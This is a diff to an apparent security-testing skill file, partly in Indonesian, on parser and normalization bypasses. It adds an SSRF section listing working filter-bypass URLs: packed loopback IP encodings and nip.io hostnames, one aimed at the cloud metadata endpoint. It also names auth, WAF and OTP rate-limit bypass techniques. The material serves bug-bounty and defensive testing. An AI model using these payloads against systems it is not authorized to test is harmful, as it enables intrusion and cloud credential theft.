@@ -1,6 +1,6 @@
 ---
 name: hunt-parser-bypass
-description: Parser & normalization differential bypasses — static-extension 401 bypass (?refID=1/.css), Apache /.&./ traversal, command-injection WAF obfuscation (backslash + $IFS + hex + wildcards), email normalization OTP/rate-limit bypass (plus/dots/case/comments), and prototype-pollution polyglot. Use at the 401/403 gate, when a WAF blocks a payload, when OTP attempts lock, or when filter and backend parse the same input differently.
+description: Parser & normalization differential bypasses — static-extension 401 bypass (?refID=1/.css), Apache /.&./ traversal, command-injection WAF obfuscation (backslash + $IFS + hex + wildcards), email normalization OTP/rate-limit bypass (plus/dots/case/comments), prototype-pollution polyglot, and SSRF hostname-vs-IP (packed encodings, nip.io). Use at the 401/403 gate, when a WAF blocks a payload, when OTP attempts lock, or when filter and backend parse the same input differently.
 ---
 
 # HUNT-PARSER-BYPASS — Parser & Normalization Differentials
@@ -22,6 +22,7 @@ description: Parser & normalization differential bypasses — static-extension 4
 | **Path normalization** | auth filter vs router/static handler | `?refID=1/.css`, `/.&./`, `..;/` |
 | **Token/string normalization** | rate limiter vs account lookup | `victim+1@`, `VICTIM@`, `victim(1)@` |
 | **Serialization/merge** | validator vs deep-merge | `__proto__` + `constructor.prototype` |
+| **Hostname vs IP** | allowlist hostname vs blocklist IP | packed `2130706433` / `017700000001` / `0x7f000001`, `127.0.0.1.nip.io` |
 
 Aturan emas: **selalu kirim control request dulu**, simpan status + length +
 body. `200` belum tentu HIT; `200 + data berbeda dari baseline` baru HIT.
@@ -291,6 +292,31 @@ Detail → `web2-vuln-classes` §9; field metadata → `input-validation`.
 
 ---
 
+## 6b. Hostname vs IP allowlist (SSRF)
+
+Filter memblokir string `127.0.0.1` / `localhost` / `169.254.169.254`,
+backend tetap fetch URL. Dua differential:
+
+1. **Packed encodings** (Web Security Academy) — satu integer, bukan dotted:
+   `2130706433` (decimal), `017700000001` (octal), `0x7f000001` (hex),
+   plus `127.1` dan `127.0.0.0`.
+2. **Wildcard DNS** (hakluke / nip.io) — `<anything>.<IP>.nip.io` me-resolve
+   ke `<IP>`. Hostname terlihat “aman”; resolver dapat loopback/metadata.
+
+```
+http://2130706433/
+http://017700000001/
+http://0x7f000001/
+http://127.1/
+http://127.0.0.0/
+http://127.0.0.1.nip.io/
+http://169.254.169.254.nip.io/latest/meta-data/
+```
+
+Varian: `sslip.io`, `xip.io`. Control = string terlarang 403/blocked; exploit =
+200 + data internal / metadata. Matriks lengkap: `web2-vuln-classes` §4,
+`security-arsenal` §SSRF, checklist M5.
+
 ## 7. Checklist & verdict
 
 - [ ] Control request + baseline body/len/status.
@@ -319,4 +345,8 @@ Detail → `web2-vuln-classes` §9; field metadata → `input-validation`.
   <https://x.com/BRuteLogic/status/2122692483754979435>
 - darkshadow2bd, RCE via PDF metadata, X, 2026-11-16 —
   <https://x.com/darkshadow2bd/status/2122229634125426943>
+- Web Security Academy (@WebSecAcademy), SSRF localhost encodings, X,
+  2026-11-07 — <https://x.com/WebSecAcademy/status/2119162980579344420>
+- Luke Stephens (@hakluke), nip.io SSRF wildcard DNS, X, 2026-11-06 —
+  <https://x.com/hakluke/status/2118664555114951019>
 - Ringkasan lengkap + gambar: `../_shared/resources/field-tips-2026-11.md`
